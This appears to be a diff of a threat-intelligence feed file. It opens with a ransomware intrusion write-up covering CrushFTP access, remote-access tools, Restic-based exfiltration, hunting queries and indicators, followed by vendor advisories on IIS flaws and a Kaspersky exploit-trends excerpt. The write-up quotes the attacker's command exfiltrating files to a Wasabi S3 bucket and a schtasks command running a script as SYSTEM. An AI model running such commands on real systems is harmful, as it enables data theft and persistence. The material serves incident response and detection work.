+Further investigation of 146.70.41.131,revealed a SimpleHelp server operating on port 80 using a self-signed certificate. Additionally, we identified a publicly exposed RDP service on port 6579, which revealed the hostname VM-91360.
+
+Historical HTTP scans and DNS records indicated that the IP address previously hosted multiple phishing pages primarily targeting U.S. financial companies, a victimology previously observed by the INC Ransomware group.
+
+AnyDesk
+
+In the initial phase of the intrusion, the threat actor installed AnyDesk on the beachhead using their SimpleHelp session. Analysis of the ad_svc.trace file confirmed that the threat actor transitioned to AnyDesk immediately after installation.
+
+info 2025-XX-XX 06:30:37.778 lsvc 215842158813anynet.any_socket - Client-ID: 1555653428 (FPR: 2cbee035fc53). info 2025-XX-XX 06:30:37.778 lsvc 215842158813anynet.any_socket - Logged in from 45.227.254.134:62871 on relay 53f849aa.
+
+As with the SimpleHelp server, the IP address 45.227.254.134 hosted a publicly exposed RDP service on the default port of3389, which revealed the hostname D-271.
+
+Description
+
+IP Address
+
+ANS
+
+ORG
+
+Country
+
+SimpleHelp
+
+146.70.41.131
+
+AS 9009
+
+M247 LTD New York Infrastructure
+
+United States
+
+AnyDesk
+
+45.227.254.134
+
+AS 267784
+
+XWIN UNIVERSAL LTD
+
+Lithuania
+
+Exfiltration
+
+On the fourth day of the intrusion, the threat actor initiated data exfiltration from the compromised file server. Following the connectivity check to wasabisys[.]com detailed in the Discovery section, the threat actor used SimpleHelp to drop two files:
+
+winupdate.exe: A renamed binary of Restic, an open-source backup utility that the threat actor used for data exfiltration.
+
+new.txt: A text file believed to contain a list of file paths selected for exfiltration.
+
+After dropping these files on the beachhead using SimpleHelp, the threat actor transferred them to the target file server over an RDP session.
+
+The threat actor executed a Base64-encoded PowerShell command that launched winupdate.exe (Restic) to initialize the repository and exfiltrate data using the following options:
+
+init: Initialized an encrypted backup repository at wasabisys[.]com.
+
+--files-from: Read the staged new.txt file list to exfiltrate specific targets.
+
+$env:AWS_ACCESS_KEY_ID='REDACTED' $env:AWS_SECRET_ACCESS_KEY='REDACTED' $env:RESTIC_REPOSITORY='s3:s3.wasabisys.com/REDACTED/REDACTED' $env:RESTIC_PASSWORD='password' c:\windows\system32\winupdate.exe backup --files-from C:\Users\Public\Documents\new.txt
+
+Approximately 90 minutes later, the threat actor used PowerShell to create a scheduled task named Recovery Diagnostics that ran new.ps1 as SYSTEM. This script executed a second Restic exfiltration routine, specifically targeting a user file share directory.
+
+$dateTime = (Get-Date).AddSeconds(+120).ToString("HH:mm") schtasks /create /sc once /tn "Recovery Diagnostics" /tr "powershell.exe -file C:\Users\Public\Documents\new.ps1" /st $dateTime /ru system
+
+Across several network sessions, telemetry recorded approximately 5 GB of outbound traffic to the wasabisys[.]com S3 buckets, confirming data exfiltration.
+
+Impact
+
+The threat actor initially dropped a ransomware executable on the beachhead using SimpleHelp. The threat actor then transferred the executable to multiple servers. On some servers, they placed multiple copies of the executable in different directories.
+
+We observed the following ransom note on the affected systems.
+
+Detection Engineering and Threat Hunting (DEATH)
+
+Trace CrushFTP account creation to the first successful login. Start with a newly created administrative account on an internet-facing server. Match account changes to successful logins in the native CrushFTP logs, then look for uploads and changes to login-triggered jobs under that account. In this case, the first successful logins occurred on Day 2. The threat actor used the same account on Day 4 to deploy SimpleHelp.
+
+Hunt for a file upload followed by execution through a CrushFTP job. Look for a login-triggered job that references a recently uploaded executable. Join the upload and job records by path on the same host. Check Windows process creation, service installation, and the first outbound connection to establish what ran. The renamed installer was magick.exe.
+
+Credential Access
+
+Hunt for browser database copies initiated through WMI. In Sysmon Event ID 1, look for WmiPrvSE.exe spawning a process whose command line contains both esentutl.exe and Login Data. Check destination Security Event ID 4624 (logon type 3) on the destination host for the account and source. In this intrusion, the filter returned six events covering two rounds of collection on three workstations. The process records showed database copy activity. Confirm credential recovery through collection output or other evidence.
+
+event.code:"1" AND process.parent.name:"WmiPrvSE.exe" AND process.command_line:"esentutl.exe" AND process.command_line:"Login Data"
+
+Look for Active Directory database staging on a domain controller. Hunt for ntds.dit written outside the configured database directory. Pair Sysmon file creation with a nearby write of the SYSTEM hive, archive activity, and the session that launched the writer. On Domain Controller A, cmd.exe wrote both files to the Public Documents directory, and explorer.exe later removed the archive. Compare matches with approved domain controller backups.
+
+Discovery
+
+Hunt for network scanning followed by file-share probing. Start with netscan.exe process creation on a server or workstation that rarely performs discovery, then use network flows to identify the hosts and services it reached. Look for a burst of SMB connections followed by share or write-access checks. Five NetScan launches appeared in the Day 4 and Day 5 Sysmon data. Expand the hunt to processes with similar network connection patterns to identify renamed copies of the tool.
+
+Persistence & Privilege Escalation
+
+Match new local users to Administrators group additions. Join Security Event ID 4720 with Event ID 4732 using the destination host and account SID. Use the new account SID from 4720 and MemberSid from 4732, with S-1-5-32-544 as the target group SID. In this case, the beachhead and Hyper-V recorded these sequences. On Hyper-V, a System Event ID 7045 for the AnyDesk service occurred less than four minutes after the group addition.
+
+Correlate a domain controller’s machine-account change with Netlogon activity. Group Suricata SIDs 2030870, 2035258, and 2035262 by source and destination. On the target controller, look for System Event ID 5805 and Security Event ID 4742 with ANONYMOUS LOGON changing the controller’s own account. In this intrusion, the threat actor subsequently used that account in a network logon (type 3) from Workstation D. For a separate DCSync finding, look for a replication request for changes or replication-rights use tied to the remote logon ID.
+
+Command and Control
+
+Hunt for new remote management services that initiate communications with an unapproved destination. Pair service installation and process creation with the first DNS and outbound connections from the same host. In this case, SimpleHelp on the beachhead downloaded components and began HTTP polling. Track changes in destination and search for the same endpoint on other hosts, including domain controllers.
+
+Review peer and relay evidence when hunting AnyDesk. Compare the peer in ad.trace with the connection that actually established in network telemetry. On the beachhead, the direct attempts went unanswered and the session used a separate relay. Check the application trace, service installation, and user session before attributing activity to a particular connection.
+
+Lateral Movement
+
+Detect a Restricted Admin registry write followed by an RDP logon. Search Sysmon Event ID 13 for DisableRestrictedAdmin set to DWORD zero. On the same destination, find a later Security Event ID 4624, logon type 10, with Restricted Admin enabled. A ten-minute window captured eight of nine qualifying records, including two loopbacks. File Server B’s logon followed the write by 14 minutes and 42 seconds. Track loopbacks separately and review source-side seclogo logons and RDP client ancestry when investigating Pass-the-Hash. Run the two Lucene filters against their respective channels.
+
+event.code:"13" AND message:"DisableRestrictedAdmin" AND message:"DWORD (0x00000000)"
+
+event.code:"4624" AND winlog.event_data.LogonType:"10" AND winlog.event_data.RestrictedAdminMode:"%%1842"
+
+Data Collection and Exfiltration
+
+Hunt for a renamed backup tool writing Restic temporary packs. Search Sysmon Event ID 11 for restic-temp-pack even when the executable has an unfamiliar name. Use the Sysmon process GUID or the host, process ID, and time to recover the writer’s process record and command line. The Lucene filter returned 243 file creation records. Security Event ID 4688 recorded three executions ofwinupdate.exe performing backup operations. Compare the writer, parent, and destination with approved backup jobs.
+
+event.code:"11" AND message:"restic-temp-pack"
+
+Correlate scheduled backups with outbound TLS traffic. On File Server A, the Recovery Diagnostics task ran new.ps1 as SYSTEM and launched Restic against E:\Users. Check Task Scheduler registration, action start, and completion against process and file creation. The Restic process continued writing packs after Task Scheduler recorded task completion. Join Zeek TLS records to connection records by UID, deduplicate the connections, and sum the file server’s originator bytes. We identified 28 connections to s3.wasabisys[.]com totaling approximately 4.98 GB of outbound traffic across two time windows.
+
+Defense Evasion
+
+Look for remote access software whose uninstall entry changes after installation. Review Sysmon registry events under Windows uninstall keys for unexpected processes changing product metadata. In this intrusion, PowerShell set URLUpdateInfo on the beachhead and Domain Controller A. Compare the writer to normal installer activity and check the service configuration and network traffic for evidence of a change in the live remote endpoint.
+
+Impact
+
+Correlate ransomware execution with file-system changes on each host. Match process execution to the creation of INC-README.txt and a burst of .INC filenames in Sysmon, the USN journal, or the MFT. Count affected hosts using the process and file evidence together. Backup Server A and File Server B showed the first wave. The later Hyper-V collection established a third affected system on Day 7.
+
+Behavioral Correlation Rules
+
+File-transfer service to remote access. Correlate a successful administrative login, a new upload, execution of the uploaded file through a login-triggered job, and the first outbound activity by the resulting remote access tool. Join the application events by account, session, or job, and the endpoint events by host, executable path, and time.
+
+Backup tooling to cloud storage exfiltration. Correlate an unexpected writer of Restic temporary packs with a new script-backed task or an interactive backup process, then check for sustained outbound traffic to an unapproved storage destination. Group by source host and time. A Wasabi DNS lookup alone identifies a host to investigate.
+
+RDP re-entry during recovery. Hunt for a remote session from a previously compromised host followed by local account creation, an Administrators group addition, and a new remote access service on the destination. On Hyper-V, the Day 7 chain appeared in the later native Windows logs. Include recovery collections when reviewing the original intrusion window.
+
+Timeline
+
+Diamond Model
+
+Indicators
+
+Atomic
+
+185.196.8.195 - CrushFTP exploitation source 91.199.163.108 - CrushFTP logon over HTTP, magick.exe upload 86.54.42.126 - CrushFTP logon over HTTPS 146.70.41.131 - SimpleHelp C2 45.227.254.134 - AnyDesk 63.247.183.113 - SimpleHelp server (installer and component download) 38.27.106.103 - Wasabi's shared S3 infrastructure 38.27.106.105 - Wasabi's shared S3 infrastructure 38.27.106.108 - Wasabi's shared S3 infrastructure 38.27.106.109 - Wasabi's shared S3 infrastructure 38.27.106.127 - Wasabi's shared S3 infrastructure 38.27.106.130 - Wasabi's shared S3 infrastructure s3.wasabisys[.]com - Restic exfiltration s3.us-west-1.wasabisys[.]com - Wasabi connectivity check s3.us-central-1.wasabisys[.]com - Wasabi connectivity check s3.us-east-2.wasabisys[.]com - Wasabi connectivity check
+
+Computed
+
+desk.exe BBBA4243DD0BB8A3F8DC2BAD5DEAE804 026E560754CBD71C9C11C20EA9C5998AF40C0B80 71FFCDF3D2720589ACAE0334A01429BFC4E71C30C453564F31BE1D7C59146589 magick.exe a90e6fa01a309d6dc5dfc37b3ef5edfe
+
+Detections
+
+Network
+
+2049265 : ET WEB_SPECIFIC_APPS Possible CrushFTP as2-to Anonymous User Rename Attempt (CVE-2023-43177) 2017515 : ET INFO User-Agent (python-requests) Inbound to Webserver 2400037 : ET DROP Spamhaus DROP Listed Traffic Inbound group 38 2016774 : ET INFO Generic HTTP EXE Upload Inbound 2049862 : ET USER_AGENTS Observed Suspicious User-Agent (JWrapperDownloader) 2049863 : ET ADWARE_PUP SimpleHelp Remote Access Software Activity 2049805 : ET INFO Simplehelp Remote Administration Suite HTTP Server Value in Response 2018959 : ET INFO PE EXE or DLL Windows file download HTTP 2060507 : ET REMOTE_ACCESS Anydesk Relay Domain (net .anydesk .com) in DNS Lookup 2001581 : ET SCAN Behavioral Unusual Port 135 traffic Potential Scan or Infection 2001583 : ET SCAN Behavioral Unusual Port 1433 traffic Potential Scan or Infection 2001582 : ET SCAN Behavioral Unusual Port 1434 traffic Potential Scan or Infection 2030870 : ET EXPLOIT Possible Zerologon Phase 1/3 - NetrServerReqChallenge with 0x00 Client Challenge (CVE-2020-1472) 2035258 : ET EXPLOIT Zerologon Phase 2/3 - NetrServerAuthenticate2 Request with 0x00 Client Challenge and Sign and Seal Disabled (CVE-2020-1472) M1 2035262 : ET EXPLOIT Zerologon Phase 3/3 - Malicious NetrServerPasswordSet2 (CVE-2020-1472) 2010781 : ET INFO PsExec service created 2027237 : ET RPC DCERPC SVCCTL - Remote Service Control Manager Access 2025699 : ET INFO SMB Executable File Transfer 2025701 : ET INFO SMB2 NT Create AndX Request For an Executable File 2027202 : ET INFO Powershell Activity Over SMB - Likely Lateral Movement 2046656 : ET FILE_SHARING Commonly Abused File Sharing Domain (wasabisys .com) in DNS Lookup 2046657 : ET FILE_SHARING Commonly Abused File Sharing Domain (wasabisys .com) in TLS SNI 2026849 : ET INFO WinRM wsman Access - Possible Lateral Movement
+
+Sigma
+
+DFIR Private Rules:
+
+79aac315-301a-4a1d-bfdd-cec042d4930d : Impacket Python Tools File Write8e5a0a20-a5a0-47b0-8888-c11aac9678bb : Restic Backup Utility Tempory File Creation728c852b-3032-4d34-bff7-04a0c0f04771 : Remote Esentutl.exe Browser Dumping
+
+Sigma Repo:
+
+259e5a6a-b8d2-4c38-86e2-26c5e651361d : PsExec Service File Creation 06d71506-7beb-4f22-8888-e2e5e2ca7fd8 : Mimikatz Use dcc6a01e-9471-44a0-a699-71ea96f8ed8b : Exploitation Attempt Of CVE-2020-1472 - Execution of ZeroLogon PoC b52e84a3-029e-4529-b09b-71d19dd27e94 : Remote Access Tool - AnyDesk Execution ca387a8e-1c84-4da3-9993-028b45342d30 : PUA - SoftPerfect Netscan Execution 95e60a2b-4705-444b-b7da-ba0ea81a3ee2 : Remote Access Tool - Simple Help Execution d6ce7ebd-260b-4323-9768-a9631c8d4db2 : RestrictedAdminMode Registry Value Tampering 8eef149c-bd26-49f2-9e5a-9b00e3af499b : Pass the Hash Activity 2 ca2092a1-c273-4878-9b4b-0d60115bf5ea : Suspicious Encoded PowerShell Command Line 6ddff2e8-ea1a-45d0-8938-93dfc1d67ae7 : PUA - Restic Backup Tool Execution 89ca78fd-b37c-4310-b3d3-81a023f83936 : Schtasks Creation Or Modification With SYSTEM Privileges 66b6be3d-55d0-4f47-9855-d69df21740ea : Local User Creation e28a5a99-da44-436d-b7a0-2afc20a5f413 : Whoami Utility Execution bd8b828d-0dca-48e1-8a63-8a58ecf2644f : Group Membership Reconnaissance Via Whoami.EXE 502b42de-4306-40b4-9596-6f590c81f073 : Local Accounts Discovery 183e7ea8-ac4b-4c23-9aec-b3dac4e401ac : Net.EXE Execution d95de845-b83c-4a9a-8a6a-4fc802ebf6c0 : Suspicious Group And Account Reconnaissance Activity Using Net.EXE 903076ff-f442-475a-b667-4f246bcc203b : Nltest.EXE Execution 5cc90652-4cbd-4241-aa3b-4b462fa5a248 : Potential Recon Activity Via Nltest.EXE fb843269-508c-4b76-8b8d-88679db22ce7 : Suspicious Execution of Powershell with Base64 b9d9cc83-380b-4ba3-8d8f-60c0e7e2930c : Suspicious PowerShell Encoded Command Patterns d0d28567-4b9a-45e2-8bbc-fb1b66a1f7f6 : Unusually Long PowerShell CommandLine
+
+Yara
+
+INDICATOR_TOOL_PWS_Mimikatz INDICATOR_TOOL_PWS_SniffPass LOLDRIVERS_MAL_Driver_Gentilkiwibenjamindelpy_Mimidrv_Mimidrvmimikatz_082A Mimikatz_Memory_Rule_1 SIGNATURE_BASE_HKTL_Chromepass mimikatz
+
+MITRE ATT&CK
+
+Exploit Public-Facing Application - T1190 Command and Scripting Interpreter: PowerShell - T1059.001 Command and Scripting Interpreter: Windows Command Shell - T1059.003 Command and Scripting Interpreter: Visual Basic - T1059.005 Command and Scripting Interpreter: Python - T1059.006 Windows Management Instrumentation - T1047 Scheduled Task/Job: Scheduled Task - T1053.005 System Services: Service Execution - T1569.002 Create Account: Local Account - T1136.001 Account Manipulation: Additional Local or Domain Groups - T1098.007 Create or Modify System Process: Windows Service - T1543.003 Exploitation for Privilege Escalation - T1068 Valid Accounts: Domain Accounts - T1078.002 Valid Accounts: Local Accounts - T1078.003 Modify Registry - T1112 Indicator Removal: File Deletion - T1070.004 Obfuscated Files or Information: Command Obfuscation - T1027.010 Masquerading: Match Legitimate Name or Location - T1036.005 Use Alternate Authentication Material: Pass the Hash - T1550.002 OS Credential Dumping: LSASS Memory - T1003.001 OS Credential Dumping: Security Account Manager - T1003.002 OS Credential Dumping: NTDS - T1003.003 OS Credential Dumping: LSA Secrets - T1003.004 OS Credential Dumping: DCSync - T1003.006 Credentials from Password Stores: Credentials from Web Browsers - T1555.003 Credentials from Password Stores: Windows Credential Manager - T1555.004 Account Discovery: Local Account - T1087.001 Account Discovery: Domain Account - T1087.002 Permission Groups Discovery: Local Groups - T1069.001 Permission Groups Discovery: Domain Groups - T1069.002 Domain Trust Discovery - T1482 System Owner/User Discovery - T1033 System Information Discovery - T1082 System Service Discovery - T1007 Peripheral Device Discovery - T1120 Process Discovery - T1057 File and Directory Discovery - T1083 Remote System Discovery - T1018 Network Service Discovery - T1046 Network Share Discovery - T1135 System Network Configuration Discovery - T1016 System Network Connections Discovery - T1049 Remote Services: Remote Desktop Protocol - T1021.001 Remote Services: SMB/Windows Admin Shares - T1021.002 Exploitation of Remote Services - T1210 Data from Local System - T1005 Data from Network Shared Drive - T1039 Data Staged: Local Data Staging - T1074.001 Archive Collected Data: Archive via Utility - T1560.001 Remote Access Software - T1219 Ingress Tool Transfer - T1105 Application Layer Protocol: Web Protocols - T1071.001 Exfiltration Over Web Service: Exfiltration to Cloud Storage - T1567.002 Automated Exfiltration - T1020 Data Encrypted for Impact - T1486
+
+Internal case #TB37388 PR41051
 
 ### [Ledger flaw could let attackers spend your bitcoin remotely](https://www.malwarebytes.com/blog/bugs/2026/12/ledger-flaw-could-let-attackers-spend-your-bitcoin-remotely)
 2026-12-14 · Malwarebytes Labs
@@ -23909,6 +24509,10 @@ Disclosure Timeline
 
 2026-12-11 - Coordinated public release of advisory
 
+### [NemesIIS and IIS2Bleed: Windows Servers Need Separate .NET Framework and Windows Security Updates](https://news.google.com/rss/articles/CBMizgFBVV95cUxPZE5FQkpzM01FYzZoZm9PaExIVEt4bTZDVlZCSDFPSGRDLUVaM3NMVjUwbmZXbktFRlgtX1ZUcXBLdkFyelpmV1hqdWVPNmJHS0toa1lTcHc5ZHgzR2lWTkdTU1EyNkctd3A4VHZHbVdSbzk2MkFiTnlfS2dhaHRUcG1WSEZQeV80SThtY0RNdF9iaGhscThQV0ZDT2FPZUxOeXZZQ0QzbHNYMjZvMTlJeXF5SFpZSVU5V3NWdTByRkEyeGRXcUh0NlB1ZWVudw?oc=5)
+2026-12-11 · Google News: Kudelski Security · Kudelski Security
+Evidence: aggregator · 35 sources · no text
+
 ### [Microsoft Releases Update to Address CVE-2026-105519](https://blog.talosintelligence.com/microsoft-oob-cve-2026-105519/)
 2026-12-11 · Talos Intelligence · Cisco Security
 Evidence: first-party · 35 sources · full text
@@ -24098,6 +24702,26 @@ Tenable: CVE-2026-142748 (NemesIIS) FAQ
 Join Tenable's Research Special Operations (RSO) Team on Tenable Connect for further discussions on the latest cyber threats.
 
 Learn more about Tenable One, the Exposure Management Platform for the modern attack surface.
+
+### [Microsoft IIS Security Vulnerability (CVE-2026-105519)](https://sec.okta.com/articles/2026/12/microsoft-iis-security-vulnerability-cve-2026-105519/)
+2026-12-11 · Okta Blog · Okta
+Evidence: first-party · 35 sources · full text
+
+> Microsoft released an out-of-band security update for a critical vulnerability, CVE-2026-105519, in IIS
+
+What happened?
+
+Microsoft released an out-of-band security update for a critical vulnerability, CVE-2026-105519, in IIS.
+
+Okta’s response
+
+Our Security team has reviewed Microsoft’s IIS security advisory (CVE-2026-105519) published on December 10, 2026, and confirmed that neither Okta nor Auth0 production environments are affected. Exploitation relies on specific components and configurations that are not present within our architecture.
+
+Action for Okta IWA Web Agent Customers
+
+Customers who run the Okta IWA Web Agent should apply the latest Microsoft Windows security updates to all Windows servers that host the agent. Since the Okta IWA Web Agent operates on Microsoft IIS (a Windows feature) and relies on the Microsoft .NET Framework and ASP.NET, maintaining host server updates is required to mitigate underlying platform vulnerabilities.
+
+Last Update: December 11, 2026, at 3:49 PM PST
 
 ### [NemesIIS (CVE-2026-142748): Remote code execution in IIS](https://securitylabs.datadoghq.com/articles/nemesiis-exploitation-and-detection/)
 2026-12-11 · Datadog Security Labs
@@ -24315,6 +24939,22 @@ WinRAR SFX + NSSM miner (jer1.exe)
 
 DNS lookup observed during Audisrvv NSSM miner installation
 
+### [NemesIIS (CVE-2026-142748) – Sophos MDR Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-mdr-guidance)
+2026-12-11 · Sophos Blogs · Sophos
+Evidence: first-party · 35 sources · full text
+
+> We are prioritizing active and post-exploitation compromise first, so reconnaissance-only findings may take longer
+
+Please refer to the guidance below for Sophos MDR. We will continue to update this page as the situation changes if any additional actions are recommended for this product.
+
+We're on it, 24x7. MDR is actively monitoring, detecting, hunting and responding now, so there is no need to raise a threat hunt request for peace of mind.
+
+Help us act faster. Set your response mode to Authorize and deploy agents everywhere you can, so we can see more and contain threats sooner.
+
+Act on every recommendation we send.
+
+If you think you have an active incident, call us. We are prioritizing active and post-exploitation compromise first, so reconnaissance-only findings may take longer. MDR Plus includes critical incident response, so use it.
+
 ### [NemesIIS (CVE-2026-142748) – Sophos Firewall Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-firewall-guidance)
 2026-12-11 · Sophos Blogs · Sophos
 Evidence: first-party · 35 sources · full text
@@ -24336,50 +24976,6 @@ Contain a compromised web server. Block outbound traffic from web servers by def
 Turn on Active Threat Response (ATR) and Synchronized Security. Set ATR to log and drop, where your license includes it (Xstream Protection bundle). With Synchronized Security, the firewall can isolate a server when endpoint sees w3wp.exe launching suspicious processes. With the network protection bundle, you can start an ATR trial from Fusion if you haven't used a free trial in the last 90 days.
 
 Log it and review it. Turn on full logging on web rules and send logs to Sophos Central or your SIEM. Check inbound traffic since Dec 8, using Netflow in Fusion if logs have rotated. A quiet log does not mean a clean server. Customers not on Fusion can still search for firewall tables for up to 90 days of telemetry.
-
-### [NemesIIS (CVE-2026-142748) – Sophos Endpoint Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-endpoint-guidance)
-2026-12-11 · Sophos Blogs · Sophos
-Evidence: first-party · 35 sources · full text
-
-> Turn it on globally first: if the global setting is off, per-server settings have no effect
-
-Turn on tamper protection on every server. Payloads include EDR killers, and tamper protection stops them from switching Sophos off. Turn it on globally first: if the global setting is off, per-server settings have no effect. See Tamper Protection.
-
-Keep servers current. Confirm each IIS server has Sophos server protection installed, is checking in to Sophos Fusion and is fully up to date, so the latest protection capabilities reach it. Reboot to finish updates, and keep Windows patched.
-
-Deploy agents to every unprotected device. Help customers find servers and computers that have no Sophos agent by comparing the Sophos Fusion device list with Active Directory and their asset inventory, then install one on each. Start with internet-facing servers. Use the Server installer for servers and the Endpoint installer for Windows and macOS computers. Devices must be able to reach Sophos Fusion, so customers may need to adjust routing or firewall rules. See Install software.
-
-Check your threat policy. Verify that any disabled setting has a valid reason, and enable it if not. Your account health check shows what is disabled and is recommended to be enabled: https://fusion.sophos.com/manage/account-health-check-report
-
-Additionally, make sure IPS is on for Servers and Endpoints where possible:
-
-Threat Protection Policy:
-
-Protect Network Traffic ->
-
-Prevent malicious network traffic with packet inspection (IPS).
-
-Where possible, switch on the XDR trial. It lets you hunt with the Threat Hunt Assistant (see below). If you have issues, contact support.
-
-### [Microsoft IIS Security Vulnerability (CVE-2026-105519)](https://sec.okta.com/articles/2026/12/microsoft-iis-security-vulnerability-cve-2026-105519/)
-2026-12-11 · Okta Blog · Okta
-Evidence: first-party · 35 sources · full text
-
-> Microsoft released an out-of-band security update for a critical vulnerability, CVE-2026-105519, in IIS
-
-What happened?
-
-Microsoft released an out-of-band security update for a critical vulnerability, CVE-2026-105519, in IIS.
-
-Okta’s response
-
-Our Security team has reviewed Microsoft’s IIS security advisory (CVE-2026-105519) published on December 10, 2026, and confirmed that neither Okta nor Auth0 production environments are affected. Exploitation relies on specific components and configurations that are not present within our architecture.
-
-Action for Okta IWA Web Agent Customers
-
-Customers who run the Okta IWA Web Agent should apply the latest Microsoft Windows security updates to all Windows servers that host the agent. Since the Okta IWA Web Agent operates on Microsoft IIS (a Windows feature) and relies on the Microsoft .NET Framework and ASP.NET, maintaining host server updates is required to mitigate underlying platform vulnerabilities.
-
-Last Update: December 11, 2026, at 3:49 PM PST
 
 ### [How Mozilla used GPT-6 Cyber to find 146 Firefox bugs](https://openai.com/business/customer-stories/mozilla-firefox-security)
 2026-12-11 · OpenAI Blog
@@ -36899,6 +37495,10 @@ Bitdefender managed detection and response (MDR) uses software inventory data to
 
 Detection and prevention: We do not claim that any GravityZone layer blocks exploitation of this flaw, because the mechanism is not public and we have not tested against it. What we can say is how the relevant layer works. Advanced Threat Control (ATC), part of Process Protection, judges what a process does, not whether the program is trusted. Remote code execution through TeamViewer typically means TeamViewer would launch another process on the machine. TeamViewer itself is a trusted program and not the malicious one, so a signature scan has nothing to flag; however, ATC evaluates the process it launches and what that process does. In cases like this, where a trusted process could be used for remote code execution, ATC is typically what we monitor most closely, and it gives us early warning signs, even for true zero-days.
 
+### [Black Hat Europe 2026: Git Push Flaw Fixed in Under Two Hours, Prompt Injection Has No Full Fix](https://news.google.com/rss/articles/CBMi3gFBVV95cUxPemNrYUJqVEdXVzYzOEg2MVpCcXhySXVwaFd4WUZXYnJUU294S2hvY0ZQaTRhc2ZmQWxUbm1Md01TbGh6dVNBdzlVNlVVMk05WEdaZEpDX0RRTWtyN3RUYTROZ2xkRWFzcTNRV1l4eGt3aGh3WEIxT1FHRFNaTnpTUkxSV1J5bWszSmJMaGdGaWI2czZ1TDZUN0pNY25YUXItMTc3Wmp3bGFkVEhVSHVTbnJjdkF6U3ExVmRzeVhzaV9VRTI1aUtOZEpiSExNbEM3RjVCVHE0eEV5eEtGVXc?oc=5)
+2026-12-08 · Google News: Kudelski Security · Kudelski Security
+Evidence: aggregator · aggregator only · no text
+
 ### [What Autonomous Offensive Testing Reveals About Modern Cloud Exploitability](https://www.wiz.io/blog/ai-offensive-security-report-key-takeaways)
 2026-12-08 · Wiz Blog · Wiz
 Evidence: first-party · single source · full text
@@ -41047,232 +41647,6 @@ Stay on top of the latest vulnerability research by adding JFrog Security Resear
 
 NOTE: The code samples used in this blog are illustrations provided as-is for educational purposes only and are not for production use.
 
-### [Exploits and vulnerabilities in Q3 2026](https://securelist.com/vulnerabilities-and-exploits-in-q3-2026/122124/)
-2026-12-01 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
-
-> Kaspersky promptly released a security fix, noting that exploiting the vulnerability could only partially disrupt the product
-
-It is no exaggeration to say that in Q3 2026 AI tools became a routine way to find and track vulnerabilities. The vulnerability landscape is badly out of balance: software vendors cannot keep up with the volume of security issues being found, mainly due to the widespread use of AI to hunt for them. As a result, attackers can learn about vulnerabilities well before patches are released.
-
-Statistics on registered vulnerabilities
-
-This section provides statistical data on registered vulnerabilities. The data comes from the Kaspersky vulnerability knowledge base. It contains data not only from the CVE database, but also from the Russian BDU database and the GitHub Advisory Database (GHSA), so figures for previous reporting periods may differ from those published in earlier reports.
-
-In Q3 2026, we continued to see a rapid increase in the number of registered vulnerabilities worldwide. Some vendors have even paused or changed the format of their vulnerability submission programs. The reasons are obvious: reports are increasingly being generated with AI tools, and vulnerabilities are now discovered many times faster than they can be verified and fixed. The rapid growth is also still fueled by the problem we described in the previous report: AI-generated code can reach production unreviewed because there is not enough time to review it.
-
-Total published vulnerabilities per month from 2022 through 2026 (download)
-
-The trend in vulnerability registration is becoming exponential. It will likely stop once validators appear that automatically check what new vulnerability reports actually contain.
-
-Next, let us look at the number of new critical vulnerabilities (CVSS > 9.0) for each month from Q1 2022 through the end of Q3 2026.
-
-Total critical vulnerabilities published per month from 2022 through 2026 (download)
-
-In Q3, the number of published critical vulnerabilities almost doubled compared with the previous reporting period. This correlates with the growth in the total number of vulnerabilities registered during the quarter. However, after peaking in August, the number of critical vulnerabilities dropped in September. We expect the number to continue decreasing next quarter. Such fluctuations are typical of the vulnerability landscape. They occur because some vulnerabilities have not yet been assigned a severity rating, or because the responsible disclosure window has not closed and details cannot yet be made public.
-
-Exploitation statistics
-
-This section presents statistics on exploit use in Q3 2026. The data comes from open sources and our telemetry.
-
-Windows and Linux vulnerability exploitation
-
-In Q3 2026, the researcher known as Nightmare Eclipse (or Chaotic Eclipse) continued to publish named vulnerabilities. The security issues they found earlier affected only Windows subsystems. Now, however, they have also started describing vulnerabilities in third-party products that rely on operating system features. So far, they have published a number of vulnerabilities in various security solutions for Windows. None of these were security issues that allow arbitrary code execution. At the time the technical details were published, none of them had been assigned a CVE ID.
-
-LegacyHive: a race condition in the User Profile Service (ProfSvc). Winning the race lets an attacker control what data the service loads into the Windows registry. No full exploitation of this vulnerability has been demonstrated publicly.
-
-HardBreacher: a vulnerability that allowed writing to the System32 directory through interaction with the Kaspersky Endpoint Security user interface process. Kaspersky promptly released a security fix, noting that exploiting the vulnerability could only partially disrupt the product. Indeed, the code published by the researcher was unstable: the exploit did not always work and did not lead to privilege escalation, as Nightmare Eclipse themselves stated. The same applies to many other vulnerabilities published by the researcher. Such “demos” can serve as a primitive for interacting with highly privileged Windows processes, but they cannot be considered full-fledged exploits.
-
-PrettyPrague: a sandbox escape vulnerability in Avast Antivirus. The code provided by the researcher made it possible to dump the SAM database and run commands as the SYSTEM user.
-
-FalconFlank: a vulnerability that allows running commands as the SYSTEM user on systems with CrowdStrike Falcon, via its automatic removal of malicious Microsoft Office macros.
-
-GreenSection: a memory corruption vulnerability in NVIDIA drivers. Successful exploitation may allow attacks on applications that use the graphics subsystem, but the researcher provided no examples of exploiting the vulnerability for privilege escalation. Nightmare Eclipse links this vulnerability to the dwm.exe process, which has previously been found to contain a number of privilege escalation vulnerabilities. However, no exploitation examples are publicly available, and the main GreenSection project has been deleted. As in other cases, there is no working exploit. According to the researcher, though, the data provided is enough to write a complete attack kill chain.
-
-ShieldBreak (CVE-2026-69414): a privilege escalation vulnerability in the Microsoft Defender engine. It bypasses the fix for another vulnerability also published by Nightmare Eclipse: RoguePlanet (CVE-2026-50656).
-
-ShieldCrash: a vulnerability in the Microsoft Defender engine that bypasses the patch for ShieldBreak.
-
-BigDiskBuster: a denial-of-service vulnerability that blocks Microsoft Defender from updating its antivirus databases, while the product appears fully functional.
-
-Judging by the content of the posts, the researcher was not describing how the vulnerabilities could be exploited in practice. Instead, they were sharing parts of their research, which they called “drafts.” However, given the advances in AI tooling, the disclosed data may be enough to create a complete, working exploit, because the Nightmare Eclipse publications are effectively a comprehensive set of instructions. It is worth noting that, as of the report’s publication, the disclosure of these vulnerabilities has not led to widespread exploitation.
-
-The largest share of detections still comes from the same long-standing “veteran” vulnerabilities in Windows software:
-
-CVE-2018-0802: a remote code execution (RCE) vulnerability in the Equation Editor component.
-
-CVE-2017-11882: another RCE vulnerability also affecting Equation Editor.
-
